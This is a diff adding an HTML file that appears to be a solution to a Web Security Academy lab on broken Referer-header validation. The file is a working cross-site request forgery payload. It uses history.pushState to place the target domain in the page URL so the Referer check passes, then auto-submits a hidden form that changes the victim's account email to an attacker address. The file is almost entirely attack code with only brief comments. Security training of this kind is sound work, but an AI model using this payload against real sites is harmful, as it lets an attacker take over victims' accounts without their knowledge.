@@ -1,0 +1,14 @@
+<!-- Broken validation of referer header -->
+
+<!-- Including the vulnerable sites domain in our domain  -->
+<script>
+      history.pushState('', '', '?0aac004004ad548280590816001b007a.web-security-academy.net/');
+</script>
+
+<form method="POST" action="https://0aac004004ad548280590816001b007a.web-security-academy.net/my-account/change-email">
+    <input type="hidden" name="email" value="useris@pwned.net">
+</form>
+
+<script>
+    document.forms[0].submit();
+</script>
